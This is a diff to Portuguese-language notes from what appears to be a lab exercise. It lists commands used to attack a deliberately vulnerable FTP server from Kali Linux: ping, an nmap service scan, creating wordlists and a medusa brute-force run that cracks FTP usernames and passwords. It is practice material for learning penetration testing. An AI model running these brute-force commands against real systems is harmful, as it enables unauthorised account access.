@@ -1,23 +1,18 @@
-Aqui será informado todos os codigo utilizados em cada um dos testes realizados:
-
 Teste FTP:
 
-Primeiro no servidor vulnerabel de teste foi usando o 'ifconfig' para localizar o ip do alvo de teste
+Primeiro, no servidor vulnerável de teste, usei o ifconfig para localizar o IP do alvo de teste.
 
-Agora no kali linux:
+Agora no Kali Linux:
 
-'ping -c 3 Ip' - Teste de comunicação entre as maquinas.
+ping -c 3 IP — Teste de comunicação entre as máquinas.
 
-'nmap sV -p 21,22,80,445,139 IP' - Para localizar portas abertas.
+nmap -sV -p 21,22,80,445,139 IP — Para localizar portas abertas.
 
-'ftp IP' - para teste de conecção com  a porta:
+ftp IP — Para teste de conexão com a porta.
 
-'echo -e "wordlists" wordlists.txt' - Para criação de usuarios e senhas comuns.
+echo -e "wordlists" > wordlists.txt — Para criação das listas de usuários e senhas comuns.
 
-'medusa  -h IP -U wordlist_usuarios.txt -P wordlist_senhas.txt -M ftp -t 6' - usado para quebra de usuario e senha em força bruta apos isso e somente realizar o login com usuario e senha descoberto.
-
-
-
+medusa -h IP -U wordlist_usuarios.txt -P wordlist_senhas.txt -M ftp -t 6 — Usado para quebra de usuário e senha por força bruta. Após isso, basta realizar o login com o usuário e a senha descobertos.
 
 
 
